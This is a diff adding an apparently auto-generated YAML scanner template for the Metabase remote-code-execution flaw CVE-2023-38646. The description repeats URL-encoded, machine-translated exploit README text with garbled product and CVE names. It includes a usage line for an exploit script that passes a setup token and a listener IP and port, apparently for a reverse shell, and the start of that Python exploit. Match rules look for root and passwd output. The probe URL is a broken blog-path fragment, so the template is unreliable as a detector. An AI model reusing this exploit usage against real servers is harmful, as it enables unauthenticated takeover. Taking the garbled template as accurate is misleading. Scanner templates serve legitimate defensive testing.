@@ -1,0 +1,118 @@
+Id:
+VulnIde: 'vuln-Tss-5804'
+Name: 'Metabase 远程代码执行漏洞（CVE-2023-38646）'
+CVEId: 'CVE-2023-38646'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/2023/07/22/pre-auth-rce-metabase/）。'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Metabase 远程代码执行漏洞（CVE-2023-38646）
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#UTE-2023-38646%3C/p%3E
+  %3Cp%3E%3Cstrong%3E[kh 4sh 3 i ' s]（https://github.com/kh4sh3i/CVE-2023-38646/tree/main）的叉子，不再需要对Burp Collector。%3C/strong%3E%3C/p%3E
+  %3Cp%3E[UTE-2023-38646]（https://nvd.nist.gov/vuln/detail/CVE-2023-38646）（Metrics中的预认证RCE）：%3C/p%3E
+  %3Cblockquote%3E
+  %3Cp%3EMetspel在0.46.6.1之前开源，Metspel Enterprise在1.46.6.1之前开源，允许攻击者在服务器上以服务器的特权级别执行任意命令。利用不需要身份验证。%3C/p%3E
+  %3C/blockquote%3E
+  %3Cp%3E##用途%3Cbr%3E
+  ' python3 CVE-2023-38646.py-u %3Ca href="http://target.com"%3Ehttp://target.com%3C/a%3E -t 349fa13d-fd94-4d9b-b54f-b4ebf2df682f -i 10.10.15.101-p 5555 '%3C/p%3E
+  %3Cp%3E欲了解更多信息，请阅读此[帖子]（https://blog.assetnote.io/2023/07/22/pre-auth-rce-metabase/）。%3C/p%3E
+  %3Ch1%3E# 学分%3C/h1%3E
+  %3Cp%3E[@fay4breakme]（https://app.hackthebox.com/profile/1642382）%3C/p%3E
+  %3Cp%3E[@kh4sh3i]（https://github.com/kh4sh3i）%3C/p%3E
+  %3Cp%3E[@alex4breakme]（https://app.hackthebox.com/profile/1546865）%3C/p%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  import requests
+  import argparse
+  import base64
+  parser = argparse.ArgumentParser()
+  parser.add_argument("-u", "--url", type=str, required=True, help="Target URL")
+  parser.add_argument("-t", "--token", type=str, required=True, help="Setup-Token From /api/session/properties")
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-10391）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=110391
+  https://github.com/alexandre-pecorilla/CVE-2023-38646
+  https://github.com/kh4sh3i/CVE-2023-38646/tree/main）的叉子，不再需要对Burp
+  https://nvd.nist.gov/vuln/detail/CVE-2023-38646）（Metrics中的预认证RCE）：%3C/p%3E
+  https://github.com/kh4sh3i）%3C/p%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Metabase 远程代码执行漏洞（CVE-2023-38646）
+    Description: |
+      【语料描述】Metabase 远程代码执行漏洞（CVE-2023-38646）
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#UTE-2023-38646%3C/p%3E
+      %3Cp%3E%3Cstrong%3E[kh 4sh 3 i ' s]（https://github.com/kh4sh3i/CVE-2023-38646/tree/main）的叉子，不再需要对Burp Collector。%3C/strong%3E%3C/p%3E
+      %3Cp%3E[UTE-2023-38646]（https://nvd.nist.gov/vuln/detail/CVE-2023-38646）（Metrics中的预认证RCE）：%3C/p%3E
+      %3Cblockquote%3E
+      %3Cp%3EMetspel在0.46.6.1之前开源，Metspel Enterprise在1.46.6.1之前开源，允许攻击者在服务器上以服务器的特权级别执行任意命令。利用不需要身份验证。%3C/p%3E
+      %3C/blockquote%3E
+      %3Cp%3E##用途%3Cbr%3E
+      ' python3 CVE-2023-38646.py-u %3Ca href="http://target.com"%3Ehttp://target.com%3C/a%3E -t 349fa13d-fd94-4d9b-b54f-b4ebf2df682f -i 10.10.15.101-p 5555 '%3C/p%3E
+      %3Cp%3E欲了解更多信息，请阅读此[帖子]（https://blog.assetnote.io/2023/07/22/pre-auth-rce-metabase/）。%3C/p%3E
+      %3Ch1%3E# 学分%3C/h1%3E
+      %3Cp%3E[@fay4breakme]（https://app.hackthebox.com/profile/1642382）%3C/p%3E
+      %3Cp%3E[@kh4sh3i]（https://github.com/kh4sh3i）%3C/p%3E
+      %3Cp%3E[@alex4breakme]（https://app.hackthebox.com/profile/1546865）%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      import requests
+      import argparse
+      import base64
+      parser = argparse.ArgumentParser()
+      parser.add_argument("-u", "--url", type=str, required=True, help="Target URL")
+      parser.add_argument("-t", "--token", type=str, required=True, help="Setup-Token From /api/session/properties")
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-10391）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-10391)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-10391). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
